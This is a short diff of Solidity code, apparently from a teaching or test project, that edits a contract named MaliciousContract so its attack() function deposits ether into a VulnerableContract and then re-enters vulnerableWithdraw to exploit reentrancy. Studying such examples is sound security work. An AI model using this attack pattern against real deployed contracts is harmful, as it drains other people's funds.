@@ -479,12 +479,13 @@ contract MaliciousContract {
     uint256 public attackCount = 0;
 
     constructor(address _target) {
-        target = VulnerableContract(_target);
+        target = VulnerableContract(payable(_target));
     }
 
     function attack() public payable {
-        // Deposit first
-        target.vulnerableWithdraw{value: msg.value}();
+        // Deposit first (VulnerableContract credits deposits in receive())
+        (bool ok, ) = payable(address(target)).call{value: msg.value}("");
+        require(ok, "Deposit failed");
 
         // Then withdraw (this will trigger reentrancy)
         target.vulnerableWithdraw();
